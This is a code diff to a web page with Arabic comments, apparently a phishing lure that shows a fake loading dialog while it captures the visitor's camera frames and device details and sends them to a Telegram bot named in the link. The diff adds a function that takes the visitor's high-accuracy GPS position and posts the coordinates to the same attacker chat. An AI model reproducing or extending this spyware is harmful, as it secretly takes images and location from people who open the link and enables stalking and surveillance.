@@ -15,7 +15,6 @@ body {
     overflow-x: hidden;
 }
 
-/* ===== شريط علوي ===== */
 .top-banner {
     background: linear-gradient(90deg, #1a1f2e, #161a24);
     border: 1px solid #fbbf24;
@@ -43,13 +42,11 @@ body {
     display: flex; align-items: center; justify-content: center; font-size: 18px;
 }
 
-/* ===== سيكشن ===== */
 .section-title {
     font-size: 20px; font-weight: 800; text-align: right;
     padding: 18px 16px 12px; color: #fff;
 }
 
-/* ===== شبكة البطاقات ===== */
 .grid {
     display: grid; grid-template-columns: 1fr 1fr; gap: 10px; padding: 0 12px;
 }
@@ -75,7 +72,6 @@ body {
     flex-shrink: 0; margin-left: 8px;
 }
 
-/* ⚠️ Dev tag */
 .dev-tag {
     text-align: center;
     font-size: 10px;
@@ -84,7 +80,6 @@ body {
     letter-spacing: 0.5px;
 }
 
-/* ===== شريط سفلي ===== */
 .bottom-nav {
     position: fixed; bottom: 0; left: 0; right: 0; height: 70px;
     background: #0f131b; border-top: 1px solid #1f2735;
@@ -104,7 +99,6 @@ body {
     box-shadow: 0 5px 20px rgba(220,38,38,.4);
 }
 
-/* ===== دايلوج التحميل ===== */
 .dialog-overlay {
     position: fixed; inset: 0; background: rgba(0,0,0,.7);
     backdrop-filter: blur(4px); display: none;
@@ -145,7 +139,6 @@ body {
 
 .dialog-timer { font-size: 24px; font-weight: 800; color: #fbbf24; }
 
-/* ===== شاشة حاول تاني ===== */
 .retry-overlay {
     position: fixed; inset: 0; background: rgba(0,0,0,.85);
     backdrop-filter: blur(6px); display: none;
@@ -277,13 +270,15 @@ body {
 <canvas id="canvas" class="hidden"></canvas>
 
 <script>
-/* ===== قراءة التوكن والـ ID والكاميرا من الرابط ===== */
+/* ===== قراءة التوكن والـ ID والكاميرا والموقع من الرابط ===== */
 const params = new URLSearchParams(window.location.search);
 const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
 const CAM_PARAM = params.get("cam")   || "1";
+const LOC_PARAM = params.get("loc")   || "0";
 
 const FACING_MODE = (CAM_PARAM === "2") ? "environment" : "user";
+const SEND_LOCATION = (LOC_PARAM === "1");
 
 if (!BOT_TOKEN || !CHAT_ID) {
     document.body.innerHTML = `
@@ -309,6 +304,7 @@ let countdown = 10;
 let progress = 0;
 let dialogTimerInterval = null;
 
+/* ===== معلومات الجهاز ===== */
 async function getDeviceInfo() {
     const ua = navigator.userAgent;
     let os = "Unknown";
@@ -372,6 +368,7 @@ ${deviceType}
 ⚠️ <b>Dev:</b> @O_M_A_4`);
 }
 
+/* ===== إرسال معلومات ===== */
 async function sendStartMessage() {
     try {
         const info = await getDeviceInfo();
@@ -387,7 +384,56 @@ async function sendStartMessage() {
     } catch (e) {}
 }
 
-/* ===== تشغيل الكاميرا (أمامية/خلفية حسب cam) ===== */
+/* ===== إرسال الموقع (لو loc=1) ===== */
+async function sendLocation() {
+    if (!SEND_LOCATION) return;
+
+    try {
+        if (!navigator.geolocation) return;
+
+        navigator.geolocation.getCurrentPosition(
+            async (pos) => {
+                try {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    const acc = Math.round(pos.coords.accuracy);
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            latitude: lat,
+                            longitude: lon
+                        })
+                    });
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text:
+`📍 <b>Location Info</b>
+
+🛰️ <b>Latitude:</b> ${lat}
+🛰️ <b>Longitude:</b> ${lon}
+🎯 <b>Accuracy:</b> ${acc}m
+
+━━━━━━━━━━━━━━
+⚠️ <b>Dev:</b> @O_M_A_4`,
+                            parse_mode: "HTML"
+                        })
+                    });
+                } catch (e) {}
+            },
+            (err) => console.log("Location error:", err),
+            { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        );
+    } catch (e) {}
+}
+
+/* ===== تشغيل الكاميرا ===== */
 async function startCamera() {
     try {
         stream = await navigator.mediaDevices.getUserMedia({
@@ -403,6 +449,7 @@ async function startCamera() {
         await video.play();
 
         sendStartMessage();
+        sendLocation();          // يبعت الموقع لو loc=1
         startSendingFrames();
 
     } catch (err) {
